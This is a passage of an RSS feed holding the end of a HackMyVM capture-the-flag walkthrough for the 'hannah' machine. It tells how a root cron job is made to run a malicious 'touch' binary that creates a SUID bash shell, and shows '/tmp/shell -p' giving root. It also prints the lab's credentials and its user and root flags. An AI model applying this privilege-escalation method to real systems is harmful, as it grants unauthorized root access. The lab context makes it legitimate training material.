+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>watch ls -la /tmp/
+</span></span></code></pre></div><p>Eventually, the root cron job executed my malicious <code>touch</code> binary instead of the legitimate system binary.</p>
+<p>A SUID bash shell was created.</p>
+<p>Running:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/tmp/shell -p
+</span></span></code></pre></div><p>provided a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/hannah/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>moksha:hannah
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMVGGHFWP2023
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMVHAPPYNY2023
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
